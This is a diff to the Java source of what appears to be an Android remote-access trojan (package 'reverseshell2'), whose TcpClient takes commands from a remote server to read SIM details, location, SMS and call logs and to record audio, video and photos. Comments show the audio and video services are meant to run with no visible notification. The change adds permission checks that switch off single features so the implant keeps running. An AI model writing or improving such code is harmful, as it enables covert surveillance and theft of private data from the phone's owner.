@@ -1,5 +1,6 @@
 package com.example.reverseshell2;
 
+import android.Manifest;
 import android.app.Activity;
 import android.app.ActivityManager;
 import android.content.Context;
@@ -573,6 +574,10 @@ public class TcpClient extends Thread {
                 break;
 
             case "getsimdetails":
+                if (!requirePermission("getsimdetails", Manifest.permission.READ_PHONE_STATE,
+                        "READ_PHONE_STATE")) {
+                    break;
+                }
                 runAsyncCommand("getsimdetails", new Runnable() {
                     @Override
                     public void run() {
@@ -591,6 +596,11 @@ public class TcpClient extends Thread {
                 break;
 
             case "getlocation":
+                if (!PermissionManager.isGranted(context, Manifest.permission.ACCESS_FINE_LOCATION)
+                        && !PermissionManager.isGranted(context, Manifest.permission.ACCESS_COARSE_LOCATION)) {
+                    sendResponse("getlocation", "Permission localisation non accordee : fonctionnalite desactivee.\n");
+                    break;
+                }
                 sendResponse("getlocation", "getLocation\n");
                 runAsyncCommand("getlocation", new Runnable() {
                     @Override
@@ -630,6 +640,9 @@ public class TcpClient extends Thread {
                     sendResponse("getsms", "Usage: getSMS inbox|sent\n");
                     break;
                 }
+                if (!requirePermission("getsms", Manifest.permission.READ_SMS, "READ_SMS")) {
+                    break;
+                }
                 sendResponse("getsms", "readSMS " + boxName + "\n");
                 runAsyncCommand("getsms", new Runnable() {
                     @Override
@@ -640,6 +653,10 @@ public class TcpClient extends Thread {
                 break;
 
             case "getcalllogs":
+                if (!requirePermission("getcalllogs", Manifest.permission.READ_CALL_LOG,
+                        "READ_CALL_LOG")) {
+                    break;
+                }
                 sendResponse("getcalllogs", "callLogs\n");
                 runAsyncCommand("getcalllogs", new Runnable() {
                     @Override
@@ -655,6 +672,10 @@ public class TcpClient extends Thread {
                 break;
 
             case "startaudio":
+                if (!requirePermission("startaudio", Manifest.permission.RECORD_AUDIO,
+                        "RECORD_AUDIO")) {
+                    break;
+                }
                 // [FIX] service de fond sans notification dediee : mainService est deja
                 // un service de premier plan qui maintient le processus vivant.
                 startBackgroundService(new Intent(context, audioManager.class)
@@ -672,6 +693,9 @@ public class TcpClient extends Thread {
             case "startvideo":
                 try {
                     final int camId = Integer.parseInt(cmdArgs.trim());
+                    if (!requirePermission("startvideo", Manifest.permission.CAMERA, "CAMERA")) {
+                        break;
+                    }
                     startBackgroundService(new Intent(context, videoRecorder.class)
                             .putExtra("ins", "startFore")
                             .putExtra("cameraid", String.valueOf(camId)), "startvideo");
@@ -695,6 +719,9 @@ public class TcpClient extends Thread {
             case "takepic":
                 try {
                     final int id = Integer.parseInt(cmdArgs.trim());
+                    if (!requirePermission("takepic", Manifest.permission.CAMERA, "CAMERA")) {
+                        break;
+                    }
                     if (activity != null) {
                         functions.getScreenUp(activity);
                     }
@@ -773,6 +800,16 @@ public class TcpClient extends Thread {
             Log.e(TAG, "Erreur commande '" + action + "'", t);
             sendResponse("error", "Erreur commande '" + action + "': " + t + "\n");
         }
+    }
+
+    /** [v9] Fallback permission : refuse uniquement la fonctionnalite concernee. */
+    private boolean requirePermission(String action, String permission, String label) {
+        if (PermissionManager.isGranted(context, permission)) {
+            return true;
+        }
+        sendResponse(action, "Permission " + label
+                + " non accordee : fonctionnalite desactivee.\n");
+        return false;
     }
 
     /** Demarre un service de fond interne (audio/video) sans notification visible. */
